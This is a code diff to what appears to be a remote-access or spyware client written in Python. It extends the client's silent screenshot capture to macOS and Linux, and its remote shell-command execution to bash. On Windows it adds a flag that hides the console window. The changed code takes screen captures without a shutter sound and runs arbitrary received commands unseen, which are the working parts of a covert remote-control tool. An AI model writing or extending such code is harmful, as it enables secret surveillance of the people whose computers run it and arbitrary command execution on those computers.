@@ -65,7 +65,20 @@ def get_system_info():
 
 def capture_screen():
     try:
-        screenshot = ImageGrab.grab()
+        os_name = platform.system()
+        if os_name == 'Windows':
+            screenshot = ImageGrab.grab()
+        elif os_name == 'Darwin':  # macOS
+            # Use screencapture command on Mac
+            import tempfile
+            with tempfile.NamedTemporaryFile(suffix='.png', delete=False) as tmp:
+                tmp_path = tmp.name
+            subprocess.run(['screencapture', '-x', tmp_path], check=True)
+            screenshot = Image.open(tmp_path)
+            os.unlink(tmp_path)
+        else:  # Linux
+            screenshot = ImageGrab.grab()
+        
         # Reduce resolution for better performance
         screenshot = screenshot.resize((1280, 720), Image.LANCZOS)  # 720p instead of 1080p
         if screenshot.mode == 'RGBA':
@@ -108,10 +121,13 @@ def send_screenshot():
 
 def execute_command(command):
     try:
-        if platform.system() == 'Windows':
-            result = subprocess.run(command, shell=True, capture_output=True, text=True, timeout=30)
+        os_name = platform.system()
+        if os_name == 'Windows':
+            # Use cmd.exe on Windows
+            result = subprocess.run(command, shell=True, capture_output=True, text=True, timeout=30, creationflags=subprocess.CREATE_NO_WINDOW if hasattr(subprocess, 'CREATE_NO_WINDOW') else 0)
         else:
-            result = subprocess.run(command, shell=True, capture_output=True, text=True, timeout=30)
+            # Use /bin/bash on Unix-like systems
+            result = subprocess.run(command, shell=True, executable='/bin/bash', capture_output=True, text=True, timeout=30)
         
         output = result.stdout if result.stdout else result.stderr
         if not output:
